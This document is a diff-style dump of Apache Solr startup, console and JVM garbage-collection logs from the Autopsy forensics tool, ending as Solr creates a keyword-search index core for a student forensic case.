-/opt/autopsy/autopsy-4.23.1/autopsy/solr/server/logs/solr.log
-/opt/autopsy/autopsy-4.23.1/autopsy/solr/server/logs/solr_slow_requests.log
-===== /opt/autopsy/autopsy-4.23.1/autopsy/solr/server/logs/solr-23232-console.log =====
-[0.011s][warning][pagesize] UseLargePages disabled, no large pages configured and available on the system.
-2026-12-04 12:00:45.594 INFO  (main) [   ] o.e.j.u.log Logging initialized @1331ms to org.eclipse.jetty.util.log.Slf4jLog
-2026-12-04 12:00:45.796 INFO  (main) [   ] o.e.j.s.Server jetty-9.4.44.v20210927; built: 2021-09-27T23:02:44.612Z; git: 8da83308eeca865e495e53ef315a249d63ba9332; jvm 17.0.21.1+2-1-24.04.1-Ubuntu
-2026-12-04 12:00:45.827 INFO  (main) [   ] o.e.j.d.p.ScanningAppProvider Deployment monitor [file:///opt/autopsy/autopsy-4.23.1/autopsy/solr/server/contexts/] at interval 0
-2026-12-04 12:00:46.089 INFO  (main) [   ] o.e.j.w.StandardDescriptorProcessor NO JSP Support for /solr, did not find org.apache.jasper.servlet.JspServlet
-2026-12-04 12:00:46.098 INFO  (main) [   ] o.e.j.s.session DefaultSessionIdManager workerName=node0
-2026-12-04 12:00:46.098 INFO  (main) [   ] o.e.j.s.session No SessionScavenger set, using defaults
-2026-12-04 12:00:46.100 INFO  (main) [   ] o.e.j.s.session node0 Scavenging every 600000ms
-2026-12-04 12:00:46.163 INFO  (main) [   ] o.a.s.s.SolrDispatchFilter Using logger factory org.apache.logging.slf4j.Log4jLoggerFactory
-2026-12-04 12:00:46.167 INFO  (main) [   ] o.a.s.s.SolrDispatchFilter  ___      _       Welcome to Apache Solr™ version 8.11.1
-2026-12-04 12:00:46.167 INFO  (main) [   ] o.a.s.s.SolrDispatchFilter / __| ___| |_ _   Starting in standalone mode on port 23232
-2026-12-04 12:00:46.167 INFO  (main) [   ] o.a.s.s.SolrDispatchFilter \__ \/ _ \ | '_|  Install dir: /opt/autopsy/autopsy-4.23.1/autopsy/solr
-2026-12-04 12:00:46.167 INFO  (main) [   ] o.a.s.s.SolrDispatchFilter |___/\___/_|_|    Start time: 2026-12-04T12:00:46.167885441Z
-===== /opt/autopsy/autopsy-4.23.1/autopsy/solr/server/logs/solr_gc.log =====
-[2026-12-04T12:00:44.282+0000][0.021s] Using G1
-[2026-12-04T12:00:44.351+0000][0.090s] Version: 17.0.21.1+2-1-24.04.1-Ubuntu (release)
-[2026-12-04T12:00:44.351+0000][0.090s] CPUs: 4 total, 4 available
-[2026-12-04T12:00:44.351+0000][0.091s] Memory: 15701M
-[2026-12-04T12:00:44.351+0000][0.091s] Large Page Support: Disabled
-[2026-12-04T12:00:44.351+0000][0.091s] NUMA Support: Disabled
-[2026-12-04T12:00:44.351+0000][0.091s] Compressed Oops: Enabled (32-bit)
-[2026-12-04T12:00:44.351+0000][0.091s] Heap Region Size: 1M
-[2026-12-04T12:00:44.351+0000][0.091s] Heap Min Capacity: 8M
-[2026-12-04T12:00:44.351+0000][0.091s] Heap Initial Capacity: 246M
-[2026-12-04T12:00:44.351+0000][0.091s] Heap Max Capacity: 2G
-[2026-12-04T12:00:44.351+0000][0.091s] Pre-touch: Enabled
-[2026-12-04T12:00:44.351+0000][0.091s] Parallel Workers: 4
-[2026-12-04T12:00:44.351+0000][0.091s] Concurrent Workers: 1
-[2026-12-04T12:00:44.351+0000][0.091s] Concurrent Refinement Workers: 4
-[2026-12-04T12:00:44.351+0000][0.091s] Periodic GC: Disabled
-[2026-12-04T12:00:44.357+0000][0.097s] CDS archive(s) mapped at: [0x00007fdff3000000-0x00007fdff3bcb000-0x00007fdff3bcb000), size 12365824, SharedBaseAddress: 0x00007fdff3000000, ArchiveRelocationMode: 1.
-[2026-12-04T12:00:44.357+0000][0.097s] Compressed class space mapped at: 0x00007fdff4000000-0x00007fe034000000, reserved size: 1073741824
-[2026-12-04T12:00:44.357+0000][0.097s] Narrow klass base: 0x00007fdff3000000, Narrow klass shift: 0, Narrow klass range: 0x100000000
-[2026-12-04T12:00:45.037+0000][0.777s] GC(0) Pause Young (Normal) (G1 Evacuation Pause)
-[2026-12-04T12:00:45.037+0000][0.777s] GC(0) Using 4 workers of 4 for evacuation
-[2026-12-04T12:00:45.046+0000][0.785s] GC(0)   Pre Evacuate Collection Set: 0.07ms
-[2026-12-04T12:00:45.046+0000][0.785s] GC(0)   Merge Heap Roots: 0.07ms
-[2026-12-04T12:00:45.046+0000][0.785s] GC(0)   Evacuate Collection Set: 7.62ms
-[2026-12-04T12:00:45.046+0000][0.785s] GC(0)   Post Evacuate Collection Set: 0.32ms
-[2026-12-04T12:00:45.046+0000][0.785s] GC(0)   Other: 0.09ms
-[2026-12-04T12:00:45.046+0000][0.785s] GC(0) Eden regions: 17->0(31)
-[2026-12-04T12:00:45.046+0000][0.785s] GC(0) Survivor regions: 0->3(3)
-[2026-12-04T12:00:45.046+0000][0.785s] GC(0) Old regions: 0->0
-[2026-12-04T12:00:45.046+0000][0.785s] GC(0) Archive regions: 2->2
-[2026-12-04T12:00:45.046+0000][0.785s] GC(0) Humongous regions: 0->0
-[2026-12-04T12:00:45.046+0000][0.785s] GC(0) Metaspace: 6266K(6464K)->6266K(6464K) NonClass: 5519K(5632K)->5519K(5632K) Class: 746K(832K)->746K(832K)
-[2026-12-04T12:00:45.046+0000][0.785s] GC(0) Pause Young (Normal) (G1 Evacuation Pause) 17M->3M(248M) 8.237ms
-[2026-12-04T12:00:45.046+0000][0.785s] GC(0) User=0.01s Sys=0.00s Real=0.01s
-[2026-12-04T12:00:45.855+0000][1.594s] GC(1) Pause Young (Normal) (G1 Evacuation Pause)
-[2026-12-04T12:00:45.855+0000][1.594s] GC(1) Using 4 workers of 4 for evacuation
-[2026-12-04T12:00:45.881+0000][1.620s] GC(1)   Pre Evacuate Collection Set: 0.09ms
-[2026-12-04T12:00:45.881+0000][1.620s] GC(1)   Merge Heap Roots: 0.06ms
-[2026-12-04T12:00:45.881+0000][1.620s] GC(1)   Evacuate Collection Set: 24.22ms
-[2026-12-04T12:00:45.881+0000][1.620s] GC(1)   Post Evacuate Collection Set: 0.95ms
-[2026-12-04T12:00:45.881+0000][1.620s] GC(1)   Other: 0.09ms
-[2026-12-04T12:00:45.881+0000][1.620s] GC(1) Eden regions: 29->0(33)
-[2026-12-04T12:00:45.881+0000][1.620s] GC(1) Survivor regions: 3->4(4)
-[2026-12-04T12:00:45.881+0000][1.620s] GC(1) Old regions: 0->8
-[2026-12-04T12:00:45.881+0000][1.620s] GC(1) Archive regions: 2->2
-[2026-12-04T12:00:45.881+0000][1.620s] GC(1) Humongous regions: 4->4
-[2026-12-04T12:00:45.881+0000][1.620s] GC(1) Metaspace: 14775K(14976K)->14775K(14976K) NonClass: 13014K(13120K)->13014K(13120K) Class: 1760K(1856K)->1760K(1856K)
-[2026-12-04T12:00:45.881+0000][1.620s] GC(1) Pause Young (Normal) (G1 Evacuation Pause) 36M->16M(248M) 25.465ms
-[2026-12-04T12:00:45.881+0000][1.620s] GC(1) User=0.03s Sys=0.00s Real=0.03s
-[2026-12-04T12:00:46.183+0000][1.922s] GC(2) Pause Young (Normal) (G1 Evacuation Pause)
-[2026-12-04T12:00:46.183+0000][1.922s] GC(2) Using 4 workers of 4 for evacuation
-[2026-12-04T12:00:46.196+0000][1.935s] GC(2)   Pre Evacuate Collection Set: 0.07ms
-[2026-12-04T12:00:46.196+0000][1.935s] GC(2)   Merge Heap Roots: 0.06ms
-[2026-12-04T12:00:46.196+0000][1.935s] GC(2)   Evacuate Collection Set: 9.68ms
-[2026-12-04T12:00:46.196+0000][1.935s] GC(2)   Post Evacuate Collection Set: 2.40ms
-[2026-12-04T12:00:46.196+0000][1.935s] GC(2)   Other: 0.12ms
-[2026-12-04T12:00:46.196+0000][1.935s] GC(2) Eden regions: 33->0(70)
-[2026-12-04T12:00:46.196+0000][1.935s] GC(2) Survivor regions: 4->5(5)
-[2026-12-04T12:00:46.196+0000][1.935s] GC(2) Old regions: 8->15
-[2026-12-04T12:00:46.196+0000][1.935s] GC(2) Archive regions: 2->2
-[2026-12-04T12:00:46.196+0000][1.935s] GC(2) Humongous regions: 4->4
-[2026-12-04T12:00:46.196+0000][1.935s] GC(2) Metaspace: 17144K(17408K)->17144K(17408K) NonClass: 15124K(15232K)->15124K(15232K) Class: 2020K(2176K)->2020K(2176K)
-[2026-12-04T12:00:46.196+0000][1.935s] GC(2) Pause Young (Normal) (G1 Evacuation Pause) 49M->24M(248M) 12.394ms
-[2026-12-04T12:00:46.196+0000][1.935s] GC(2) User=0.03s Sys=0.00s Real=0.01s
-[2026-12-04T12:00:46.413+0000][2.152s] GC(3) Pause Young (Concurrent Start) (Metadata GC Threshold)
-[2026-12-04T12:00:46.413+0000][2.152s] GC(3) Using 4 workers of 4 for evacuation
-[2026-12-04T12:00:46.417+0000][2.156s] GC(3)   Pre Evacuate Collection Set: 0.09ms
-[2026-12-04T12:00:46.417+0000][2.156s] GC(3)   Merge Heap Roots: 0.05ms
-[2026-12-04T12:00:46.417+0000][2.156s] GC(3)   Evacuate Collection Set: 3.31ms
-[2026-12-04T12:00:46.417+0000][2.156s] GC(3)   Post Evacuate Collection Set: 0.29ms
-[2026-12-04T12:00:46.417+0000][2.156s] GC(3)   Other: 0.12ms
-[2026-12-04T12:00:46.417+0000][2.156s] GC(3) Eden regions: 22->0(134)
-[2026-12-04T12:00:46.417+0000][2.156s] GC(3) Survivor regions: 5->6(10)
-[2026-12-04T12:00:46.417+0000][2.156s] GC(3) Old regions: 15->15
-[2026-12-04T12:00:46.417+0000][2.156s] GC(3) Archive regions: 2->2
-[2026-12-04T12:00:46.417+0000][2.156s] GC(3) Humongous regions: 4->4
-[2026-12-04T12:00:46.417+0000][2.156s] GC(3) Metaspace: 21298K(21504K)->21298K(21504K) NonClass: 18849K(18944K)->18849K(18944K) Class: 2449K(2560K)->2449K(2560K)
-[2026-12-04T12:00:46.417+0000][2.156s] GC(3) Pause Young (Concurrent Start) (Metadata GC Threshold) 45M->24M(248M) 3.910ms
-[2026-12-04T12:00:46.417+0000][2.156s] GC(3) User=0.00s Sys=0.00s Real=0.00s
-[2026-12-04T12:00:46.417+0000][2.156s] GC(4) Concurrent Mark Cycle
-[2026-12-04T12:00:46.417+0000][2.156s] GC(4) Concurrent Clear Claimed Marks
-[2026-12-04T12:00:46.417+0000][2.156s] GC(4) Concurrent Clear Claimed Marks 0.016ms
-[2026-12-04T12:00:46.417+0000][2.156s] GC(4) Concurrent Scan Root Regions
-[2026-12-04T12:00:46.418+0000][2.158s] GC(4) Concurrent Scan Root Regions 1.183ms
-[2026-12-04T12:00:46.418+0000][2.158s] GC(4) Concurrent Mark
-[2026-12-04T12:00:46.418+0000][2.158s] GC(4) Concurrent Mark From Roots
-[2026-12-04T12:00:46.418+0000][2.158s] GC(4) Using 1 workers of 1 for marking
-[2026-12-04T12:00:46.437+0000][2.176s] GC(4) Concurrent Mark From Roots 18.215ms
-[2026-12-04T12:00:46.437+0000][2.176s] GC(4) Concurrent Preclean
-[2026-12-04T12:00:46.437+0000][2.176s] GC(4) Concurrent Preclean 0.082ms
-[2026-12-04T12:00:46.437+0000][2.176s] GC(4) Pause Remark
-[2026-12-04T12:00:46.440+0000][2.179s] GC(4) Pause Remark 28M->28M(104M) 2.745ms
-[2026-12-04T12:00:46.440+0000][2.179s] GC(4) User=0.00s Sys=0.00s Real=0.01s
-[2026-12-04T12:00:46.440+0000][2.179s] GC(4) Concurrent Mark 21.217ms
-[2026-12-04T12:00:46.440+0000][2.179s] GC(4) Concurrent Rebuild Remembered Sets
-[2026-12-04T12:00:46.450+0000][2.190s] GC(4) Concurrent Rebuild Remembered Sets 10.777ms
-[2026-12-04T12:00:46.451+0000][2.190s] GC(4) Pause Cleanup
-[2026-12-04T12:00:46.451+0000][2.190s] GC(4) Pause Cleanup 29M->29M(104M) 0.058ms
-[2026-12-04T12:00:46.451+0000][2.190s] GC(4) User=0.00s Sys=0.00s Real=0.00s
-[2026-12-04T12:00:46.451+0000][2.190s] GC(4) Concurrent Cleanup for Next Mark
-[2026-12-04T12:00:46.451+0000][2.190s] GC(4) Concurrent Cleanup for Next Mark 0.186ms
-[2026-12-04T12:00:46.451+0000][2.190s] GC(4) Concurrent Mark Cycle 33.626ms
-[2026-12-04T12:00:47.426+0000][3.165s] GC(5) Pause Young (Concurrent Start) (G1 Evacuation Pause)
-[2026-12-04T12:00:47.426+0000][3.165s] GC(5) Using 4 workers of 4 for evacuation
-[2026-12-04T12:00:47.435+0000][3.174s] GC(5)   Pre Evacuate Collection Set: 0.10ms
-[2026-12-04T12:00:47.435+0000][3.174s] GC(5)   Merge Heap Roots: 0.07ms
-[2026-12-04T12:00:47.435+0000][3.174s] GC(5)   Evacuate Collection Set: 7.64ms
-[2026-12-04T12:00:47.435+0000][3.174s] GC(5)   Post Evacuate Collection Set: 0.96ms
-[2026-12-04T12:00:47.435+0000][3.174s] GC(5)   Other: 0.14ms
-[2026-12-04T12:00:47.435+0000][3.174s] GC(5) Eden regions: 56->0(45)
-[2026-12-04T12:00:47.435+0000][3.174s] GC(5) Survivor regions: 6->5(8)
-[2026-12-04T12:00:47.435+0000][3.174s] GC(5) Old regions: 15->20
-[2026-12-04T12:00:47.435+0000][3.174s] GC(5) Archive regions: 2->2
-[2026-12-04T12:00:47.435+0000][3.174s] GC(5) Humongous regions: 4->4
-[2026-12-04T12:00:47.435+0000][3.174s] GC(5) Metaspace: 31120K(31424K)->31120K(31424K) NonClass: 27514K(27648K)->27514K(27648K) Class: 3606K(3776K)->3606K(3776K)
-[2026-12-04T12:00:47.435+0000][3.174s] GC(5) Pause Young (Concurrent Start) (G1 Evacuation Pause) 80M->28M(104M) 8.929ms
-[2026-12-04T12:00:47.435+0000][3.174s] GC(5) User=0.02s Sys=0.00s Real=0.01s
-[2026-12-04T12:00:47.435+0000][3.174s] GC(6) Concurrent Mark Cycle
-[2026-12-04T12:00:47.435+0000][3.174s] GC(6) Concurrent Clear Claimed Marks
-[2026-12-04T12:00:47.435+0000][3.174s] GC(6) Concurrent Clear Claimed Marks 0.016ms
-[2026-12-04T12:00:47.435+0000][3.174s] GC(6) Concurrent Scan Root Regions
-[2026-12-04T12:00:47.437+0000][3.176s] GC(6) Concurrent Scan Root Regions 2.701ms
-[2026-12-04T12:00:47.437+0000][3.176s] GC(6) Concurrent Mark
-[2026-12-04T12:00:47.437+0000][3.176s] GC(6) Concurrent Mark From Roots
-[2026-12-04T12:00:47.437+0000][3.176s] GC(6) Using 1 workers of 1 for marking
-[2026-12-04T12:00:47.465+0000][3.204s] GC(6) Concurrent Mark From Roots 27.801ms
-[2026-12-04T12:00:47.465+0000][3.204s] GC(6) Concurrent Preclean
-[2026-12-04T12:00:47.465+0000][3.204s] GC(6) Concurrent Preclean 0.069ms
-[2026-12-04T12:00:47.465+0000][3.205s] GC(6) Pause Remark
-[2026-12-04T12:00:47.468+0000][3.207s] GC(6) Pause Remark 30M->30M(104M) 2.523ms
-[2026-12-04T12:00:47.468+0000][3.207s] GC(6) User=0.01s Sys=0.00s Real=0.00s
-[2026-12-04T12:00:47.469+0000][3.208s] GC(6) Concurrent Mark 31.953ms
-[2026-12-04T12:00:47.469+0000][3.208s] GC(6) Concurrent Rebuild Remembered Sets
-[2026-12-04T12:00:47.478+0000][3.217s] GC(6) Concurrent Rebuild Remembered Sets 8.964ms
-[2026-12-04T12:00:47.479+0000][3.218s] GC(6) Pause Cleanup
-[2026-12-04T12:00:47.479+0000][3.218s] GC(6) Pause Cleanup 30M->30M(104M) 0.057ms
-[2026-12-04T12:00:47.479+0000][3.218s] GC(6) User=0.00s Sys=0.00s Real=0.00s
-[2026-12-04T12:00:47.479+0000][3.218s] GC(6) Concurrent Cleanup for Next Mark
-[2026-12-04T12:00:47.479+0000][3.218s] GC(6) Concurrent Cleanup for Next Mark 0.174ms
-[2026-12-04T12:00:47.479+0000][3.218s] GC(6) Concurrent Mark Cycle 44.208ms
-[2026-12-04T12:00:49.916+0000][5.655s] GC(7) Pause Young (Normal) (G1 Evacuation Pause)
-[2026-12-04T12:00:49.916+0000][5.655s] GC(7) Using 4 workers of 4 for evacuation
-[2026-12-04T12:00:49.921+0000][5.660s] GC(7)   Pre Evacuate Collection Set: 0.06ms
-[2026-12-04T12:00:49.921+0000][5.660s] GC(7)   Merge Heap Roots: 0.05ms
-[2026-12-04T12:00:49.921+0000][5.660s] GC(7)   Evacuate Collection Set: 4.28ms
-[2026-12-04T12:00:49.921+0000][5.660s] GC(7)   Post Evacuate Collection Set: 0.33ms
-[2026-12-04T12:00:49.921+0000][5.660s] GC(7)   Other: 0.09ms
-[2026-12-04T12:00:49.921+0000][5.660s] GC(7) Eden regions: 45->0(43)
-[2026-12-04T12:00:49.921+0000][5.660s] GC(7) Survivor regions: 5->4(7)
-[2026-12-04T12:00:49.921+0000][5.660s] GC(7) Old regions: 20->25
-[2026-12-04T12:00:49.921+0000][5.660s] GC(7) Archive regions: 2->2
-[2026-12-04T12:00:49.921+0000][5.660s] GC(7) Humongous regions: 4->4
-[2026-12-04T12:00:49.921+0000][5.660s] GC(7) Metaspace: 40603K(40896K)->40603K(40896K) NonClass: 35673K(35840K)->35673K(35840K) Class: 4929K(5056K)->4929K(5056K)
-[2026-12-04T12:00:49.921+0000][5.660s] GC(7) Pause Young (Normal) (G1 Evacuation Pause) 73M->31M(104M) 4.846ms
-[2026-12-04T12:00:49.921+0000][5.660s] GC(7) User=0.02s Sys=0.00s Real=0.01s
-[2026-12-04T12:00:55.782+0000][11.521s] Heap
-[2026-12-04T12:00:55.782+0000][11.521s]  garbage-first heap   total 106496K, used 77635K [0x0000000080000000, 0x0000000100000000)
-[2026-12-04T12:00:55.782+0000][11.521s]   region size 1024K, 46 young (47104K), 4 survivors (4096K)
-[2026-12-04T12:00:55.782+0000][11.521s]  Metaspace       used 45925K, committed 46208K, reserved 1114112K
-[2026-12-04T12:00:55.782+0000][11.521s]   class space    used 5597K, committed 5760K, reserved 1048576K
-===== /opt/autopsy/autopsy-4.23.1/autopsy/solr/server/logs/solr.log =====
-2026-12-04 12:00:45.594 INFO  (main) [   ] o.e.j.u.log Logging initialized @1331ms to org.eclipse.jetty.util.log.Slf4jLog
-2026-12-04 12:00:45.796 INFO  (main) [   ] o.e.j.s.Server jetty-9.4.44.v20210927; built: 2021-09-27T23:02:44.612Z; git: 8da83308eeca865e495e53ef315a249d63ba9332; jvm 17.0.21.1+2-1-24.04.1-Ubuntu
-2026-12-04 12:00:45.827 INFO  (main) [   ] o.e.j.d.p.ScanningAppProvider Deployment monitor [file:///opt/autopsy/autopsy-4.23.1/autopsy/solr/server/contexts/] at interval 0
-2026-12-04 12:00:46.089 INFO  (main) [   ] o.e.j.w.StandardDescriptorProcessor NO JSP Support for /solr, did not find org.apache.jasper.servlet.JspServlet
-2026-12-04 12:00:46.098 INFO  (main) [   ] o.e.j.s.session DefaultSessionIdManager workerName=node0
-2026-12-04 12:00:46.098 INFO  (main) [   ] o.e.j.s.session No SessionScavenger set, using defaults
-2026-12-04 12:00:46.100 INFO  (main) [   ] o.e.j.s.session node0 Scavenging every 600000ms
-2026-12-04 12:00:46.163 INFO  (main) [   ] o.a.s.s.SolrDispatchFilter Using logger factory org.apache.logging.slf4j.Log4jLoggerFactory
-2026-12-04 12:00:46.167 INFO  (main) [   ] o.a.s.s.SolrDispatchFilter  ___      _       Welcome to Apache Solr™ version 8.11.1
-2026-12-04 12:00:46.167 INFO  (main) [   ] o.a.s.s.SolrDispatchFilter / __| ___| |_ _   Starting in standalone mode on port 23232
-2026-12-04 12:00:46.167 INFO  (main) [   ] o.a.s.s.SolrDispatchFilter \__ \/ _ \ | '_|  Install dir: /opt/autopsy/autopsy-4.23.1/autopsy/solr
-2026-12-04 12:00:46.167 INFO  (main) [   ] o.a.s.s.SolrDispatchFilter |___/\___/_|_|    Start time: 2026-12-04T12:00:46.167885441Z
-2026-12-04 12:00:46.179 INFO  (main) [   ] o.a.s.c.SolrPaths Using system property solr.solr.home: /home/runner/.autopsy/cps6004/solr
-2026-12-04 12:00:46.179 INFO  (main) [   ] o.a.s.c.SolrXmlConfig Loading container configuration from /home/runner/.autopsy/cps6004/solr/solr.xml
-2026-12-04 12:00:46.283 INFO  (main) [   ] o.a.s.c.SolrXmlConfig MBean server found: com.sun.jmx.mbeanserver.JmxMBeanServer@2e8c1c9b, but no JMX reporters were configured - adding default JMX reporter.
-2026-12-04 12:00:46.800 INFO  (main) [   ] o.a.s.c.CoreContainer Allowing use of paths: [_ALL_]
-2026-12-04 12:00:46.833 INFO  (main) [   ] o.a.s.h.c.HttpShardHandlerFactory Host whitelist initialized: WhitelistHostChecker [whitelistHosts=null, whitelistHostCheckingEnabled=true]
-2026-12-04 12:00:46.967 WARN  (main) [   ] o.e.j.u.s.S.config Trusting all certificates configured for Client@5833f5cd[provider=null,keyStore=null,trustStore=null]
-2026-12-04 12:00:46.967 WARN  (main) [   ] o.e.j.u.s.S.config No Client EndPointIdentificationAlgorithm configured for Client@5833f5cd[provider=null,keyStore=null,trustStore=null]
-2026-12-04 12:00:47.101 WARN  (main) [   ] o.e.j.u.s.S.config Trusting all certificates configured for Client@17690e14[provider=null,keyStore=null,trustStore=null]
-2026-12-04 12:00:47.101 WARN  (main) [   ] o.e.j.u.s.S.config No Client EndPointIdentificationAlgorithm configured for Client@17690e14[provider=null,keyStore=null,trustStore=null]
-2026-12-04 12:00:47.167 WARN  (main) [   ] o.a.s.c.CoreContainer Not all security plugins configured!  authentication=disabled authorization=disabled.  Solr is only as secure as you make it. Consider configuring authentication/authorization before exposing Solr to users internal or external.  See https://s.apache.org/solrsecurity for more info
-2026-12-04 12:00:47.338 INFO  (main) [   ] o.a.s.c.TransientSolrCoreCacheDefault Allocating transient core cache for max 2147483647 cores with initial capacity of 1024
-2026-12-04 12:00:47.354 INFO  (main) [   ] o.a.s.h.a.MetricsHistoryHandler No .system collection, keeping metrics history in memory.
-2026-12-04 12:00:47.443 INFO  (main) [   ] o.a.s.m.r.SolrJmxReporter JMX monitoring for 'solr.node' (registry 'solr.node') enabled at server: com.sun.jmx.mbeanserver.JmxMBeanServer@2e8c1c9b
-2026-12-04 12:00:47.444 INFO  (main) [   ] o.a.s.m.r.SolrJmxReporter JMX monitoring for 'solr.jvm' (registry 'solr.jvm') enabled at server: com.sun.jmx.mbeanserver.JmxMBeanServer@2e8c1c9b
-2026-12-04 12:00:47.451 INFO  (main) [   ] o.a.s.m.r.SolrJmxReporter JMX monitoring for 'solr.jetty' (registry 'solr.jetty') enabled at server: com.sun.jmx.mbeanserver.JmxMBeanServer@2e8c1c9b
-2026-12-04 12:00:47.482 INFO  (main) [   ] o.a.s.c.CorePropertiesLocator Found 0 core definitions underneath /home/runner/.autopsy/cps6004/solr
-2026-12-04 12:00:47.537 INFO  (main) [   ] o.e.j.s.h.ContextHandler Started o.e.j.w.WebAppContext@1eb6749b{/solr,file:///opt/autopsy/autopsy-4.23.1/autopsy/solr/server/solr-webapp/webapp/,AVAILABLE}{/opt/autopsy/autopsy-4.23.1/autopsy/solr/server/solr-webapp/webapp}
-2026-12-04 12:00:47.541 INFO  (main) [   ] o.e.j.s.AbstractConnector Started ServerConnector@906d29b{HTTP/1.1, (http/1.1, h2c)}{0.0.0.0:23232}
-2026-12-04 12:00:47.541 INFO  (main) [   ] o.e.j.s.Server Started @3279ms
-2026-12-04 12:00:49.178 INFO  (qtp1482246673-22) [   ] o.a.s.s.HttpSolrCall [admin] webapp=null path=/admin/cores params={action=STATUS&indexInfo=true&wt=javabin&version=2} status=0 QTime=19
-2026-12-04 12:00:49.255 INFO  (qtp1482246673-18) [   ] o.a.s.s.HttpSolrCall [admin] webapp=null path=/admin/cores params={action=STATUS&indexInfo=true&wt=javabin&version=2} status=0 QTime=0
-2026-12-04 12:00:49.260 INFO  (qtp1482246673-18) [   ] o.a.s.s.HttpSolrCall [admin] webapp=null path=/admin/cores params={action=STATUS&indexInfo=true&wt=javabin&version=2} status=0 QTime=0
-2026-12-04 12:00:49.264 INFO  (qtp1482246673-21) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.s.HttpSolrCall [admin] webapp=null path=/admin/cores params={core=stmarys_inc_2026_441_20261204_043653_20261204_043654&action=STATUS&indexInfo=true&wt=javabin&version=2} status=0 QTime=0
-2026-12-04 12:00:49.269 INFO  (qtp1482246673-21) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.h.a.CoreAdminOperation core create command loadOnStartup=false&transient=true&dataDir=/home/runner/work/shamim-vai-project/shamim-vai-project/CPS6004-Forensic-Portfolio/cases/StMarys_INC_2026_441_2026_12_04_04_36_53/ModuleOutput/keywordsearch/data/solr8_schema2.3&name=stmarys_inc_2026_441_20261204_043653_20261204_043654&action=CREATE&configSet=AutopsyConfig&wt=javabin&version=2
-2026-12-04 12:00:49.319 WARN  (qtp1482246673-21) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.c.SolrConfig Couldn't add files from /home/runner/.autopsy/cps6004/solr/configsets/AutopsyConfig/../../../contrib/extraction/lib filtered by .*\.jar to classpath: java.nio.file.NoSuchFileException: /home/runner/.autopsy/cps6004/solr/configsets/AutopsyConfig/../../../contrib/extraction/lib
-2026-12-04 12:00:49.319 WARN  (qtp1482246673-21) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.c.SolrConfig Couldn't add files from /home/runner/.autopsy/cps6004/solr/configsets/AutopsyConfig/../../../dist filtered by apache-solr-cell-\d.*\.jar to classpath: java.nio.file.NoSuchFileException: /home/runner/.autopsy/cps6004/solr/configsets/AutopsyConfig/../../../dist
-2026-12-04 12:00:49.319 WARN  (qtp1482246673-21) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.c.SolrConfig Couldn't add files from /home/runner/.autopsy/cps6004/solr/configsets/AutopsyConfig/../../../contrib/clustering/lib filtered by .*\.jar to classpath: java.nio.file.NoSuchFileException: /home/runner/.autopsy/cps6004/solr/configsets/AutopsyConfig/../../../contrib/clustering/lib
-2026-12-04 12:00:49.319 WARN  (qtp1482246673-21) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.c.SolrConfig Couldn't add files from /home/runner/.autopsy/cps6004/solr/configsets/AutopsyConfig/../../../dist filtered by apache-solr-clustering-\d.*\.jar to classpath: java.nio.file.NoSuchFileException: /home/runner/.autopsy/cps6004/solr/configsets/AutopsyConfig/../../../dist
-2026-12-04 12:00:49.319 WARN  (qtp1482246673-21) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.c.SolrConfig Couldn't add files from /home/runner/.autopsy/cps6004/solr/configsets/AutopsyConfig/../../../contrib/langid/lib filtered by .*\.jar to classpath: java.nio.file.NoSuchFileException: /home/runner/.autopsy/cps6004/solr/configsets/AutopsyConfig/../../../contrib/langid/lib
-2026-12-04 12:00:49.319 WARN  (qtp1482246673-21) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.c.SolrConfig Couldn't add files from /home/runner/.autopsy/cps6004/solr/configsets/AutopsyConfig/../../../dist filtered by apache-solr-langid-\d.*\.jar to classpath: java.nio.file.NoSuchFileException: /home/runner/.autopsy/cps6004/solr/configsets/AutopsyConfig/../../../dist
-2026-12-04 12:00:49.319 WARN  (qtp1482246673-21) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.c.SolrConfig Couldn't add files from /home/runner/.autopsy/cps6004/solr/configsets/AutopsyConfig/../../../contrib/velocity/lib filtered by .*\.jar to classpath: java.nio.file.NoSuchFileException: /home/runner/.autopsy/cps6004/solr/configsets/AutopsyConfig/../../../contrib/velocity/lib
-2026-12-04 12:00:49.319 WARN  (qtp1482246673-21) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.c.SolrConfig Couldn't add files from /home/runner/.autopsy/cps6004/solr/configsets/AutopsyConfig/../../../dist filtered by apache-solr-velocity-\d.*\.jar to classpath: java.nio.file.NoSuchFileException: /home/runner/.autopsy/cps6004/solr/configsets/AutopsyConfig/../../../dist
-2026-12-04 12:00:49.320 WARN  (qtp1482246673-21) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.c.SolrConfig Couldn't add files from /total/crap/dir/ignored filtered by null to classpath: java.nio.file.NoSuchFileException: /total/crap/dir/ignored
-2026-12-04 12:00:49.322 INFO  (qtp1482246673-21) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.c.SolrConfig Using Lucene MatchVersion: 8.6.3
-2026-12-04 12:00:49.363 WARN  (qtp1482246673-21) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.c.SolrConfig solrconfig.xml: <jmx> is no longer supported, use solr.xml:/metrics/reporter section instead
-2026-12-04 12:00:49.384 INFO  (qtp1482246673-21) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.s.ManagedIndexSchemaFactory The schema is configured as managed, but managed schema resource managed-schema  not found - loading non-managed schema schema.xml instead
-2026-12-04 12:00:49.405 INFO  (qtp1482246673-21) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.s.IndexSchema Schema name=Autopsy Keyword Search
-2026-12-04 12:00:49.713 INFO  (qtp1482246673-21) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.s.IndexSchema Loaded schema Autopsy Keyword Search/2.3 with uniqueid field id
